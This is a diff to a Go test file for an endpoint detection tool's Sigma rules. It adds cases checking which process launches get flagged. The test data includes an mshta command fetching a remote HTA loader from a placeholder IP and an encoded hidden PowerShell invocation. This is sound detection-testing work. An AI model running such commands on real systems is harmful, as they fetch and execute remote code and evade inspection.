@@ -25,8 +25,15 @@ func TestSigma_BuiltinRulesMatch(t *testing.T) {
 			wantRules: []string{"edr-007"},
 		},
 		{
-			name: "shell started by explorer",
+			name: "plain interactive shell started by explorer is not flagged",
 			event: processEvent("cmd.exe", `C:\Windows\System32\cmd.exe`, `cmd.exe /c dir`,
+				`C:\Windows\explorer.exe`),
+			agentOS:   "windows",
+			wantRules: nil,
+		},
+		{
+			name: "mshta proxy started by explorer",
+			event: processEvent("mshta.exe", `C:\Windows\System32\mshta.exe`, `mshta.exe http://198.51.100.10/loader.hta`,
 				`C:\Windows\explorer.exe`),
 			agentOS:   "windows",
 			wantRules: []string{"edr-014"},
@@ -36,7 +43,7 @@ func TestSigma_BuiltinRulesMatch(t *testing.T) {
 			event: processEvent("powershell.exe", `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,
 				"powershell.exe -nop -w hidden -enc SQBFAFgA", `C:\Windows\explorer.exe`),
 			agentOS: "windows",
-			// The shell was started by explorer, which edr-014 also reports.
+			// The obfuscated shell was started by explorer, which edr-014 also reports.
 			wantRules: []string{"edr-001", "edr-014"},
 		},
 		{
